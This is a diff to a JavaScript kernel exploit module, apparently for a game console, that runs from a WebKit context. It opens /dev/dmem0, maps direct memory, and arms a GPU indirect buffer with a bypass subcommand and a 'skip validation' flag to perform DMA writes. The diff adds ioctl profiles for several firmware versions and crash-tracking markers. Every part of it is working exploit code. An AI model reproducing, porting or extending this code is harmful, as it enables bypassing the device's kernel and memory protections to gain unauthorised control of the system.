@@ -23,6 +23,11 @@ import { int64 } from "./utils/int64.js";
 const DMEM_ALLOC = 0xC0288001;
 const GC_IOCTL   = 0xC0848119;
 const SUBCMD_BYPASS = 0x10001;
+const GCIB_KERNEL_PROFILES = {
+  "13.60": { DMEM_ALLOC, GC_IOCTL, SUBCMD_BYPASS },
+  "14.00": { DMEM_ALLOC, GC_IOCTL, SUBCMD_BYPASS },
+  "14.40": { DMEM_ALLOC, GC_IOCTL, SUBCMD_BYPASS },
+};
 const PAGE = 0x4000;
 const PAGE_DWORDS = PAGE / 4;
 const O_RDWR = 2;
@@ -63,7 +68,15 @@ function cfg() {
 
 export async function runKernelExploit(p, chain, log) {
   const say = (m, t) => log("[gcib] " + m, t || "log");
+  const mark = (s) => { try { localStorage.setItem("gcib_step", s); } catch (e) {} };
+  try {
+    const prev = localStorage.getItem("gcib_step");
+    if (prev && prev !== "done") say("prev run died at: " + prev, "error");
+  } catch (e) {}
+  mark("enter");
   const C = cfg();
+  const fw = window.fw_str || "13.60";
+  const K = GCIB_KERNEL_PROFILES[fw] || GCIB_KERNEL_PROFILES["13.60"];
 
   const sys = async (nr, ...a) => (await chain.syscall(nr, ...a)).low | 0;
   const hex = (v) => {
@@ -78,7 +91,7 @@ export async function runKernelExploit(p, chain, log) {
   };
 
   // ---------- Stage 0 ----------
-  say("stage0: opening devices");
+  say("stage0: opening devices (fw=" + fw + (GCIB_KERNEL_PROFILES[fw] ? "" : ", 13.60 GCIB fallback") + ")");
   const dmfd = await sys(SYS_OPEN, p.stringify("/dev/dmem0"), O_RDWR, 0);
   say("/dev/dmem0 fd=" + dmfd + (dmfd < 0 ? " errno=" + (-dmfd) : ""), dmfd < 0 ? "error" : "info");
   if (dmfd < 0) throw new Error("dmem0 unreachable from webkit");
@@ -97,7 +110,7 @@ export async function runKernelExploit(p, chain, log) {
     p.write8(req.add32(0x10), new int64(PAGE, 0));       // len
     p.write8(req.add32(0x18), new int64(PAGE, 0));       // align
     p.write4(req.add32(0x20), GARLIC);                   // type = 3 (WC GARLIC)
-    const r = await sys(SYS_IOCTL, dmfd, DMEM_ALLOC, req);
+    const r = await sys(SYS_IOCTL, dmfd, K.DMEM_ALLOC, req);
     if (r < 0) return new int64(0xffffffff, 0xffffffff);
     return p.read8(req);
   };
@@ -253,8 +266,10 @@ export async function runKernelExploit(p, chain, log) {
     }
   };
 
+  mark("pre-findDynsym");
   say("resolving sceKernelMapDirectMemory in libkernel (data segments only)...");
   const syms = findDynsym(["sceKernelMapDirectMemory", "__error"]);
+  mark("post-findDynsym");
   say("MapDirectMemory=" + (syms.sceKernelMapDirectMemory ? hex(syms.sceKernelMapDirectMemory) : "null") +
       " __error=" + (syms.__error ? hex(syms.__error) : "null"));
 
@@ -272,7 +287,9 @@ export async function runKernelExploit(p, chain, log) {
       for (const prot of [PROT_SCE_ALL, PROT_RW]) {
         const outBuf = p.malloc(0x10, 1);
         p.write8(outBuf, new int64(0, 0));
+        mark("pre-MapDirectMemory " + label + " prot=0x" + prot.toString(16));
         const rc = await chain.call(syms.sceKernelMapDirectMemory, outBuf, PAGE, prot, 0, pa, PAGE);
+        mark("post-MapDirectMemory " + label);
         const va = p.read8(outBuf);
         say(label + " MapDirectMemory prot=0x" + prot.toString(16) + " rc=" + hex(rc) + " va=" + hex(va),
             !isBadVa(va) ? "info" : "error");
@@ -280,7 +297,9 @@ export async function runKernelExploit(p, chain, log) {
       }
     }
     for (const prot of [PROT_SCE_ALL, PROT_RW]) {
+      mark("pre-raw-mmap " + label);
       const va = await chain.syscall(SYS_MMAP, 0, PAGE, prot, MAP_SHARED, dmfd, pa);
+      mark("post-raw-mmap " + label);
       say(label + " raw mmap prot=0x" + prot.toString(16) + " va=" + hex(va) + " errno=" + (await getErrno()));
       if (!isBadVa(va)) return va;
     }
@@ -295,6 +314,7 @@ export async function runKernelExploit(p, chain, log) {
     throw new Error("mmap failed (all MapDirectMemory and raw mmap attempts returned error)");
 
   // Fill entire cmd page with NOP pairs once (safe tail for any overfetch).
+  mark("pre-cmd-nop-fill");
   for (let i = 0; i < PAGE_DWORDS; i += 2) {
     p.write4(vaCmd.add32(i * 4), NOP_HDR);
     p.write4(vaCmd.add32((i + 1) * 4), 0);
@@ -340,18 +360,18 @@ export async function runKernelExploit(p, chain, log) {
   const armIB = async (nDwords) => {
     const buf = p.malloc(0x100, 1);
     for (let i = 0; i < 0x100; i += 4) p.write4(buf.add32(i), 0);
-    p.write4(buf.add32(0), SUBCMD_BYPASS);
+    p.write4(buf.add32(0), K.SUBCMD_BYPASS);
     p.write4(buf.add32(4), paCmd.low >>> 0); // IB base (low 32 bits of PA)
     p.write4(buf.add32(8), nDwords);         // IB size in dwords
     p.write4(buf.add32(12), C.ibFlags >>> 0); // flags (0 = skip validation)
-    return await sys(SYS_IOCTL, gfd, GC_IOCTL, buf);
+    return await sys(SYS_IOCTL, gfd, K.GC_IOCTL, buf);
   };
 
   const resetIB = async () => {
     const buf = p.malloc(0x100, 1);
     for (let i = 0; i < 0x100; i += 4) p.write4(buf.add32(i), 0);
-    p.write4(buf.add32(0), SUBCMD_BYPASS);
-    await sys(SYS_IOCTL, gfd, GC_IOCTL, buf);
+    p.write4(buf.add32(0), K.SUBCMD_BYPASS);
+    await sys(SYS_IOCTL, gfd, K.GC_IOCTL, buf);
   };
 
   // ---------- Stage 2: WRITE_DATA test ----------
@@ -359,8 +379,11 @@ export async function runKernelExploit(p, chain, log) {
   say("stage2: WRITE_DATA test dst=" + hex(wrDstBase) + " (" + (C.wrRawPa ? "PA" : "VA") + ") IB base lo32=0x" +
       (paCmd.low >>> 0).toString(16));
   const wb = buildWritePackets(wrDstBase, MAGIC);
+  mark("pre-loadBuf-write");
   loadBuf(wb);
+  mark("pre-armIB");
   const armR = await armIB(wb.length);
+  mark("post-armIB ret=" + armR);
   say("IB arm ret=" + armR + " dwords=" + wb.length, armR === 0 ? "info" : "error");
   if (armR !== 0) {
     await resetIB();
@@ -443,6 +466,7 @@ export async function runKernelExploit(p, chain, log) {
   say("self-read target[0..3]=" + Array.from(test).map((x) => x.toString(16)));
 
   await resetIB();
+  mark("done");
   say("done. Tunables: window.GCIB_CFG = {wrRawPa, dmaDstVa, dmaDirRead, pollMs,...} then reload to retest");
   return { done: true, dmaWrite: dmaWriteOk };
 }
